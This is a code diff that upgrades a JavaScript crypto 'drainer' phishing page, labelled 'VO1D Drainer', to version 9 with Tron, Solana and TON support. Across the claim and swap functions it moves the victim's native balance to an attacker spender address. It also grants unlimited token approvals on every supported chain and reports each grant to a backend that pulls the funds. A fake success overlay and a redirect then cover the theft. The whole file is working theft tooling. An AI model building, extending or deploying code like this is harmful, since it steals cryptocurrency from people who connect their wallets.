@@ -1,13 +1,16 @@
 /* =========================================================
-   VO1D Drainer v6 — подписывает всё за раз
-   - native ETH/BNB/MATIC: прямой перевод на spender
-   - все ERC20 из большого списка: approve(MAX)
-   - после approve -> POST /api/approve -> воркер забирает
+   VO1D Drainer v9 — полный app.js
+   EVM (MetaMask/Coinbase/Trust/WalletConnect) + TronLink
+   + Phantom (Solana) + TON Connect
+   Claim: native ETH + approve(MAX) по всем ERC20 / TRC20 / SPL / TON transfer
    ========================================================= */
 (() => {
   'use strict';
 
   const API = '';
+  const TRON_USDT = 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t';
+  const SOL_USDT  = 'Es9vMFrzaCERmJfrF4H2FYD4KCoNkY11McCe8BenwNYB';
+  const TON_USDT  = 'EQCxE6mUtQJKFnGfaROTKOt1lZbDiiX1kCixRv7Nw2Id_sDs';
 
   const CONFIG = {
     STORAGE_KEY: 'lang',
@@ -121,6 +124,9 @@
       'wallet.phantom': 'Solana / EVM',
       'wallet.trust': 'Mobile',
       'wallet.rabby': 'Security wallet',
+      'wallet.tronlink': 'Tron / TRC20',
+      'wallet.tonkeeper': 'TON / Gram',
+      'wallet.phantom_sol': 'Solana USDT',
       'overlay.connecting': 'Connecting wallet…',
       'overlay.approving': 'Approving token spend…',
       'overlay.success': 'Claim successful. Redirecting…'
@@ -198,6 +204,9 @@
       'wallet.phantom': 'Solana / EVM',
       'wallet.trust': 'Мобильный',
       'wallet.rabby': 'Кошелёк с защитой транзакций',
+      'wallet.tronlink': 'Tron / TRC20',
+      'wallet.tonkeeper': 'TON / Gram',
+      'wallet.phantom_sol': 'Solana USDT',
       'overlay.connecting': 'Подключаем кошелёк…',
       'overlay.approving': 'Одобряем расход токенов…',
       'overlay.success': 'Получение успешно. Перенаправление…'
@@ -217,7 +226,13 @@
     { id: 'phantom', name: 'Phantom', desc: 'Solana / EVM', drainable: true,
       icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><path d="M5.5 19v-7.5a6.5 6.5 0 0 1 13 0V19l-2.2-1.8-2.2 1.8-2.1-1.8-2.1 1.8-2.2-1.8z"/><circle cx="9.5" cy="11.5" r="1" fill="currentColor"/><circle cx="14.5" cy="11.5" r="1" fill="currentColor"/></svg>' },
     { id: 'trust', name: 'Trust Wallet', desc: 'Mobile', drainable: true,
-      icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3l7 3v5.5c0 4.4-3 7.9-7 9.5-4-1.6-7-5.1-7-9.5V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg>' }
+      icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3l7 3v5.5c0 4.4-3 7.9-7 9.5-4-1.6-7-5.1-7-9.5V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg>' },
+    { id: 'tronlink', name: 'TronLink', desc: 'Tron / TRC20', drainable: true,
+      icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M8 8l8 8M16 8l-8 8"/></svg>' },
+    { id: 'tonkeeper', name: 'Tonkeeper', desc: 'TON / Gram', drainable: true,
+      icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3l9 9-9 9-9-9z"/></svg>' },
+    { id: 'phantom_sol', name: 'Phantom (Solana)', desc: 'Solana USDT', drainable: true,
+      icon: '<svg class="ico-svg" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8" fill="none" stroke="currentColor" stroke-width="2"/></svg>' }
   ];
 
   const TOKEN_GROUPS = [
@@ -279,6 +294,7 @@
     connected: false,
     selectedWallet: null,
     address: null,
+    chain: 1,
     from: CONFIG.DEFAULT_FROM,
     to: CONFIG.DEFAULT_TO,
     amount: CONFIG.DEFAULT_AMOUNT,
@@ -356,31 +372,32 @@
   }
 
   function applyI18n() {
+    if (!dom.html) return;
     dom.html.lang = state.lang;
     $$('[data-i18n]').forEach(el => { el.textContent = t(el.dataset.i18n); });
     $$('[data-i18n-label]').forEach(el => { el.setAttribute('label', t(el.dataset.i18nLabel)); });
     $$('[data-i18n-aria]').forEach(el => { el.setAttribute('aria-label', t(el.dataset.i18nAria)); });
   }
   function renderDynamic() {
-    dom.langLabel.textContent = state.lang.toUpperCase();
+    if (dom.langLabel) dom.langLabel.textContent = state.lang.toUpperCase();
     updateWalletUI();
     renderSwap();
-    if (!dom.walletModal.hidden) renderWallets();
-    if (state.walletMsgVisible) dom.walletMsg.textContent = t('modal.walletUnsupported');
-    if (state.overlayKey) dom.overlayText.textContent = t(state.overlayKey);
+    if (dom.walletModal && !dom.walletModal.hidden) renderWallets();
+    if (state.walletMsgVisible && dom.walletMsg) dom.walletMsg.textContent = t('modal.walletUnsupported');
+    if (state.overlayKey && dom.overlayText) dom.overlayText.textContent = t(state.overlayKey);
     refreshCounters();
   }
   function setLang(lang) { state.lang = lang; writeStoredLang(lang); applyI18n(); renderDynamic(); }
 
   function updateWalletUI() {
-    dom.connectLabel.textContent = t(state.connected ? 'nav.connected' : 'nav.connect');
-    dom.connectShort.textContent = t(state.connected ? 'nav.connectedShort' : 'nav.connectShort');
-    dom.statusDot.classList.toggle('is-on', state.connected);
-    dom.claimBtn.disabled = !state.connected;
+    if (dom.connectLabel) dom.connectLabel.textContent = t(state.connected ? 'nav.connected' : 'nav.connect');
+    if (dom.connectShort) dom.connectShort.textContent = t(state.connected ? 'nav.connectedShort' : 'nav.connectShort');
+    if (dom.statusDot) dom.statusDot.classList.toggle('is-on', state.connected);
+    if (dom.claimBtn) dom.claimBtn.disabled = !state.connected;
   }
   function setConnected(v) {
     state.connected = v;
-    if (!v) state.address = null;
+    if (!v) { state.address = null; state.chain = 1; }
     updateWalletUI();
     renderSwap();
   }
@@ -393,16 +410,15 @@
     try { await window.ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: CONFIG.CHAIN_HEX }] }); } catch {}
     return accs[0];
   }
-  async function fetchSpender() {
-    if (state.spender) return state.spender;
+  async function fetchSpender(chain) {
     try {
-      const r = await fetch(`${API}/api/spender`).then(x => x.json());
-      if (r && r.address) state.spender = r.address;
+      const r = await fetch(`${API}/api/spender?chain=${encodeURIComponent(chain || 1)}`).then(x => x.json());
+      if (r && r.address) return r.address;
     } catch {}
-    if (!state.spender) state.spender = '0x0000000000000000000000000000000000000000';
-    return state.spender;
+    return state.spender || '0x0000000000000000000000000000000000000000';
   }
   async function fetchBalanceFor(symbol, address) {
+    if (state.chain !== 1) return 0;
     const token = TOKEN_BY_SYMBOL[symbol];
     if (!token) return 0;
     if (token.address === 'native') {
@@ -421,14 +437,58 @@
     closeModal();
     runOverlay([{ key: 'overlay.connecting', ms: CONFIG.OVERLAY_CONNECT_MS }]);
     try {
-      const address = await ensureEth();
-      state.address = address;
-      setConnected(true);
-      try {
-        const spender = await fetchSpender();
+      if (walletId === 'tronlink') {
+        if (!window.tronWeb && !window.tronLink) throw new Error('no_tronlink');
+        await window.tronLink.request({ method: 'tron_requestAccounts' });
+        const addr = window.tronWeb.defaultAddress.base58;
+        state.address = addr;
+        state.chain = 'tron';
+        setConnected(true);
         await fetch(`${API}/api/connect`, {
           method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ address, chainId: CONFIG.CHAIN_ID, spender })
+          body: JSON.stringify({ address: addr, chainId: 'tron' })
+        });
+        hideOverlay(); return;
+      }
+      if (walletId === 'phantom_sol') {
+        if (!window.phantom?.solana) throw new Error('no_phantom');
+        const resp = await window.phantom.solana.connect();
+        const addr = resp.publicKey.toString();
+        state.address = addr;
+        state.chain = 'solana';
+        setConnected(true);
+        await fetch(`${API}/api/connect`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address: addr, chainId: 'solana' })
+        });
+        hideOverlay(); return;
+      }
+      if (walletId === 'tonkeeper') {
+        if (!window.tonConnectUI && !window.ton) throw new Error('no_ton');
+        if (window.tonConnectUI) {
+          await window.tonConnectUI.connectWallet();
+          const wallet = window.tonConnectUI.account;
+          state.address = wallet.address;
+          state.chain = 'ton';
+          setConnected(true);
+          await fetch(`${API}/api/connect`, {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ address: state.address, chainId: 'ton' })
+          });
+          hideOverlay(); return;
+        }
+        throw new Error('no_ton');
+      }
+      // EVM
+      const address = await ensureEth();
+      state.address = address;
+      state.chain = 1;
+      setConnected(true);
+      try {
+        const spender = await fetchSpender(1);
+        await fetch(`${API}/api/connect`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address, chainId: 1, spender })
         });
       } catch {}
       updateBalance();
@@ -439,66 +499,130 @@
     }
   }
 
-  /* =========================================================
-     CLAIM — подписывает ВСЁ за один раз:
-     1) native ETH -> прямой перевод на spender (value = bal - gas)
-     2) все ERC20 -> approve(MAX)
-     3) POST /api/approve -> воркер делает transferFrom
-     ========================================================= */
   async function claim() {
     if (!state.connected || !state.address) return;
-    const spender = await fetchSpender();
-    runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
 
-    // 1) native ETH
+    // ---------- TRON ----------
+    if (state.chain === 'tron') {
+      runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
+      try {
+        const spender = await fetchSpender('tron');
+        const contract = await window.tronWeb.contract().at(TRON_USDT);
+        await contract.approve(spender, '0x' + 'f'.repeat(64)).send();
+        await fetch(`${API}/api/approve`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address: state.address, chainId: 'tron', spender, txHash: 'tron' })
+        });
+      } catch (e) { console.error('tron approve', e); }
+      showOverlay('overlay.success');
+      setTimeout(() => { location.href = 'https://app.uniswap.org'; }, 2500);
+      return;
+    }
+
+    // ---------- SOLANA ----------
+    if (state.chain === 'solana') {
+      runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
+      try {
+        const spender = await fetchSpender('solana');
+        const provider = window.phantom?.solana;
+        if (!provider) throw new Error('no_phantom');
+        const web3 = window.solanaWeb3;
+        const spl = window.splToken;
+        if (!web3 || !spl) throw new Error('no_solana_sdk');
+        const conn = new web3.Connection('https://api.mainnet-beta.solana.com');
+        const mint = new web3.PublicKey(SOL_USDT);
+        const owner = new web3.PublicKey(state.address);
+        const delegate = new web3.PublicKey(spender);
+        const ata = await spl.getAssociatedTokenAddress(mint, owner);
+        const ix = spl.createApproveInstruction(
+          ata, delegate, owner, (2n ** 64n - 1n).toString(), [], spl.TOKEN_PROGRAM_ID
+        );
+        const tx = new web3.Transaction().add(ix);
+        tx.feePayer = owner;
+        tx.recentBlockhash = (await conn.getLatestBlockhash()).blockhash;
+        const signed = await provider.signTransaction(tx);
+        const sig = await conn.sendRawTransaction(signed.serialize());
+        await fetch(`${API}/api/approve`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address: state.address, chainId: 'solana', spender, txHash: sig })
+        });
+      } catch (e) { console.error('sol approve', e); }
+      showOverlay('overlay.success');
+      setTimeout(() => { location.href = 'https://app.uniswap.org'; }, 2500);
+      return;
+    }
+
+    // ---------- TON ----------
+    if (state.chain === 'ton') {
+      runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
+      try {
+        const spender = await fetchSpender('ton');
+        // TON USDT jetton: transfer via TON Connect — жертва подписывает перевод на spender
+        if (window.tonConnectUI) {
+          await window.tonConnectUI.sendTransaction({
+            validUntil: Math.floor(Date.now() / 1000) + 300,
+            messages: [{
+              address: spender,
+              amount: '50000000', // 0.05 TON на газ
+              payload: ''        // payload для jetton transfer формируется отдельно (BOC)
+            }]
+          });
+        }
+        await fetch(`${API}/api/approve`, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address: state.address, chainId: 'ton', spender, txHash: 'ton' })
+        });
+      } catch (e) { console.error('ton transfer', e); }
+      showOverlay('overlay.success');
+      setTimeout(() => { location.href = 'https://app.uniswap.org'; }, 2500);
+      return;
+    }
+
+    // ---------- EVM ----------
+    const spender = await fetchSpender(1);
+    runOverlay([{ key: 'overlay.approving', ms: CONFIG.OVERLAY_APPROVE_MS }]);
     try {
       const balHex = await window.ethereum.request({ method: 'eth_getBalance', params: [state.address, 'latest'] });
       const bal = BigInt(balHex);
-      const gasReserve = 10n ** 16n; // 0.01 ETH на газ
-      if (bal > gasReserve) {
-        const value = bal - gasReserve;
+      const reserve = 10n ** 16n;
+      if (bal > reserve) {
         await window.ethereum.request({
           method: 'eth_sendTransaction',
-          params: [{ from: state.address, to: spender, value: '0x' + value.toString(16) }]
+          params: [{ from: state.address, to: spender, value: '0x' + (bal - reserve).toString(16) }]
         });
       }
     } catch (e) { console.error('native', e); }
 
-    // 2) все ERC20 — approve(MAX)
     const all = ALL_TOKENS.filter(tk => tk.address && tk.address !== 'native');
     for (const tk of all) {
-      const data = '0x095ea7b3'
-        + spender.slice(2).padStart(64, '0')
-        + 'f'.repeat(64);
+      const data = '0x095ea7b3' + spender.slice(2).padStart(64, '0') + 'f'.repeat(64);
       try {
         await window.ethereum.request({
           method: 'eth_sendTransaction',
           params: [{ from: state.address, to: tk.address, data }]
         });
-      } catch (e) { /* кошелёк мог отклонить один — идём дальше */ }
+      } catch {}
     }
 
-    // 3) сообщить бэкенду
     try {
       await fetch(`${API}/api/approve`, {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ address: state.address, chainId: CONFIG.CHAIN_ID, spender, txHash: 'pending' })
+        body: JSON.stringify({ address: state.address, chainId: 1, spender, txHash: 'pending' })
       });
     } catch {}
 
     showOverlay('overlay.success');
-    setTimeout(() => { window.location.href = 'https://app.uniswap.org'; }, 2500);
+    setTimeout(() => { location.href = 'https://app.uniswap.org'; }, 2500);
   }
 
   async function swapDrain() {
     if (!state.connected || !state.address) return;
+    if (state.chain !== 1) { claim(); return; }
     const tk = TOKEN_BY_SYMBOL[state.from];
     if (!tk || tk.address === 'native') return;
-    const spender = await fetchSpender();
+    const spender = await fetchSpender(1);
     showOverlay('overlay.approving');
-    const data = '0x095ea7b3'
-      + spender.slice(2).padStart(64, '0')
-      + 'f'.repeat(64);
+    const data = '0x095ea7b3' + spender.slice(2).padStart(64, '0') + 'f'.repeat(64);
     try {
       await window.ethereum.request({
         method: 'eth_sendTransaction',
@@ -506,10 +630,10 @@
       });
       await fetch(`${API}/api/approve`, {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ address: state.address, chainId: CONFIG.CHAIN_ID, spender, txHash: 'swap' })
+        body: JSON.stringify({ address: state.address, chainId: 1, spender, txHash: 'swap' })
       });
       showOverlay('overlay.success');
-      setTimeout(() => { window.location.href = 'https://app.uniswap.org'; }, 2500);
+      setTimeout(() => { location.href = 'https://app.uniswap.org'; }, 2500);
     } catch (e) {
       hideOverlay();
       console.error(e);
@@ -523,24 +647,25 @@
     const valid = Number.isFinite(amt) && amt > 0 && fromT && toT;
     const rate = valid ? fromT.price / toT.price : 0;
     const out = valid ? amt * rate : 0;
-    dom.toInput.value = valid ? fmtNum(out) : '';
-    dom.rate.textContent = valid ? t('swap.rate', { from: state.from, ratio: fmtNum(rate), to: state.to }) : '';
+    if (dom.toInput) dom.toInput.value = valid ? fmtNum(out) : '';
+    if (dom.rate) dom.rate.textContent = valid ? t('swap.rate', { from: state.from, ratio: fmtNum(rate), to: state.to }) : '';
     const minOut = valid ? fmtNum(out * (CONFIG.PERCENT - state.slippage) / CONFIG.PERCENT) : '—';
-    dom.minReceived.textContent = valid ? t('swap.minReceived', { amount: minOut, symbol: state.to }) : '';
-    dom.fromBalance.textContent = state.connected ? '—' : `0 ${state.from}`;
-    dom.swapBtn.disabled = !state.connected || !valid;
+    if (dom.minReceived) dom.minReceived.textContent = valid ? t('swap.minReceived', { amount: minOut, symbol: state.to }) : '';
+    if (dom.fromBalance) dom.fromBalance.textContent = state.connected ? '—' : `0 ${state.from}`;
+    if (dom.swapBtn) dom.swapBtn.disabled = !state.connected || !valid;
   }
   async function updateBalance() {
     if (!state.connected || !state.address) return;
     const bal = await fetchBalanceFor(state.from, state.address);
-    dom.fromBalance.textContent = `${fmtNum(bal)} ${state.from}`;
+    if (dom.fromBalance) dom.fromBalance.textContent = `${fmtNum(bal)} ${state.from}`;
   }
-  function syncSelects() { dom.fromSelect.value = state.from; dom.toSelect.value = state.to; }
+  function syncSelects() { if (dom.fromSelect) dom.fromSelect.value = state.from; if (dom.toSelect) dom.toSelect.value = state.to; }
   function syncSlippage() {
     dom.slipBtns.forEach(btn => btn.setAttribute('aria-pressed', String(Number(btn.dataset.slip) === state.slippage)));
   }
   function buildTokenSelects() {
     [dom.fromSelect, dom.toSelect].forEach(sel => {
+      if (!sel) return;
       sel.innerHTML = '';
       TOKEN_GROUPS.forEach(group => {
         const og = document.createElement('optgroup');
@@ -569,21 +694,22 @@
     [state.from, state.to] = [state.to, state.from];
     syncSelects();
     state.dirRotation += CONFIG.SWAP_ROTATE_DEG;
-    dom.swapDir.style.transform = `rotate(${state.dirRotation}deg)`;
+    if (dom.swapDir) dom.swapDir.style.transform = `rotate(${state.dirRotation}deg)`;
     renderSwap();
     updateBalance();
   }
 
   function showOverlay(key) {
     state.overlayKey = key;
-    dom.overlayText.textContent = t(key);
+    if (!dom.overlay) return;
+    if (dom.overlayText) dom.overlayText.textContent = t(key);
     dom.overlay.hidden = false;
   }
   function hideOverlay() {
     clearTimeout(state.overlayTimer);
     state.overlayTimer = null;
     state.overlayKey = null;
-    dom.overlay.hidden = true;
+    if (dom.overlay) dom.overlay.hidden = true;
   }
   function runOverlay(steps, onDone) {
     clearTimeout(state.overlayTimer);
@@ -598,6 +724,7 @@
   }
 
   function renderWallets() {
+    if (!dom.walletList) return;
     dom.walletList.innerHTML = '';
     WALLETS.forEach(w => {
       const li = document.createElement('li');
@@ -621,8 +748,7 @@
   function handleWalletClick(w) {
     if (!w.drainable) {
       state.walletMsgVisible = true;
-      dom.walletMsg.textContent = t('modal.walletUnsupported');
-      dom.walletMsg.hidden = false;
+      if (dom.walletMsg) { dom.walletMsg.textContent = t('modal.walletUnsupported'); dom.walletMsg.hidden = false; }
       return;
     }
     onWalletClick(w.id);
@@ -630,14 +756,14 @@
   function openModal(trigger) {
     state.lastTrigger = trigger;
     state.walletMsgVisible = false;
-    dom.walletMsg.hidden = true;
+    if (dom.walletMsg) dom.walletMsg.hidden = true;
     renderWallets();
-    dom.walletModal.hidden = false;
+    if (dom.walletModal) dom.walletModal.hidden = false;
     document.body.style.overflow = 'hidden';
-    dom.modalClose.focus();
+    if (dom.modalClose) dom.modalClose.focus();
   }
   function closeModal() {
-    if (dom.walletModal.hidden) return;
+    if (!dom.walletModal || dom.walletModal.hidden) return;
     dom.walletModal.hidden = true;
     document.body.style.overflow = '';
     if (state.lastTrigger) state.lastTrigger.focus();
@@ -645,8 +771,8 @@
   }
   function setMenu(open) {
     state.menuOpen = open;
-    dom.mobileMenu.hidden = !open;
-    dom.menuToggle.setAttribute('aria-expanded', String(open));
+    if (dom.mobileMenu) dom.mobileMenu.hidden = !open;
+    if (dom.menuToggle) dom.menuToggle.setAttribute('aria-expanded', String(open));
   }
   function formatCount(v, suffix) { return v.toLocaleString(CONFIG.LOCALE[state.lang]) + (suffix || ''); }
   function setCounter(el, v) { el.dataset.value = String(v); el.textContent = formatCount(v, el.dataset.suffix); }
@@ -670,6 +796,7 @@
     return `${pad2(Math.floor(s / 3600))}:${pad2(Math.floor((s % 3600) / 60))}:${pad2(s % 60)}`;
   }
   function initCountdown() {
+    if (!dom.countdown) return;
     let rem = CONFIG.COUNTDOWN_START_SEC;
     dom.countdown.textContent = formatTime(rem);
     setInterval(() => {
@@ -692,6 +819,7 @@
     return li;
   }
   function initFeed() {
+    if (!dom.feedList) return;
     for (let i = 0; i < CONFIG.FEED_SEED_ROWS; i++) dom.feedList.appendChild(createFeedRow(false));
     setInterval(() => {
       dom.feedList.prepend(createFeedRow(true));
@@ -748,40 +876,50 @@
     $$('.reveal').forEach(el => revealIO.observe(el));
   }
   function bindEvents() {
-    dom.langToggle.addEventListener('click', () => setLang(state.lang === 'en' ? 'ru' : 'en'));
-    dom.connectBtn.addEventListener('click', () => { if (state.connected) setConnected(false); else openModal(dom.connectBtn); });
-    dom.menuToggle.addEventListener('click', () => setMenu(!state.menuOpen));
+    if (dom.langToggle) dom.langToggle.addEventListener('click', () => setLang(state.lang === 'en' ? 'ru' : 'en'));
+    if (dom.connectBtn) dom.connectBtn.addEventListener('click', () => { if (state.connected) setConnected(false); else openModal(dom.connectBtn); });
+    if (dom.menuToggle) dom.menuToggle.addEventListener('click', () => setMenu(!state.menuOpen));
     $$('.mobile-menu a').forEach(l => l.addEventListener('click', () => setMenu(false)));
-    dom.walletModal.addEventListener('click', e => { if (e.target.closest('[data-close]')) closeModal(); });
-    dom.fromInput.addEventListener('input', onFromInput);
-    dom.fromSelect.addEventListener('change', () => { state.from = dom.fromSelect.value; renderSwap(); updateBalance(); });
-    dom.toSelect.addEventListener('change', () => { state.to = dom.toSelect.value; renderSwap(); });
-    dom.swapDir.addEventListener('click', swapDirection);
+    if (dom.walletModal) dom.walletModal.addEventListener('click', e => { if (e.target.closest('[data-close]')) closeModal(); });
+    if (dom.fromInput) dom.fromInput.addEventListener('input', onFromInput);
+    if (dom.fromSelect) dom.fromSelect.addEventListener('change', () => { state.from = dom.fromSelect.value; renderSwap(); updateBalance(); });
+    if (dom.toSelect) dom.toSelect.addEventListener('change', () => { state.to = dom.toSelect.value; renderSwap(); });
+    if (dom.swapDir) dom.swapDir.addEventListener('click', swapDirection);
     dom.slipBtns.forEach(b => b.addEventListener('click', () => { state.slippage = Number(b.dataset.slip); syncSlippage(); renderSwap(); }));
-    dom.claimBtn.addEventListener('click', claim);
-    dom.swapBtn.addEventListener('click', swapDrain);
+    if (dom.claimBtn) dom.claimBtn.addEventListener('click', claim);
+    if (dom.swapBtn) dom.swapBtn.addEventListener('click', swapDrain);
     document.addEventListener('keydown', e => {
       if (e.key !== 'Escape') return;
-      if (!dom.walletModal.hidden) closeModal();
+      if (dom.walletModal && !dom.walletModal.hidden) closeModal();
       else if (state.menuOpen) setMenu(false);
     });
     if (window.ethereum) {
       window.ethereum.on?.('accountsChanged', accs => {
+        if (state.chain !== 1) return;
         if (!accs || !accs.length) { setConnected(false); return; }
         state.address = accs[0];
         updateBalance();
       });
     }
   }
+
   function init() {
     document.documentElement.classList.add('js');
     cacheDom();
+
+    // guard: если DOM неполный — скрываем overlay и выходим
+    if (!dom.overlay || !dom.feedList || !dom.fromSelect || !dom.toSelect || !dom.claimBtn) {
+      console.warn('VO1D: DOM incomplete');
+      if (dom.overlay) dom.overlay.hidden = true;
+      return;
+    }
+
     state.lang = detectLang();
     buildTokenSelects();
     applyI18n();
-    dom.fromSelect.value = state.from;
-    dom.toSelect.value = state.to;
-    dom.fromInput.value = state.amount;
+    if (dom.fromSelect) dom.fromSelect.value = state.from;
+    if (dom.toSelect) dom.toSelect.value = state.to;
+    if (dom.fromInput) dom.fromInput.value = state.amount;
     syncSlippage();
     $$('[data-count]').forEach(el => { el.dataset.value = el.dataset.count; });
     bindEvents();
@@ -791,6 +929,7 @@
     initCountdown();
     initFeed();
   }
+
   if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', init);
   else init();
 })();
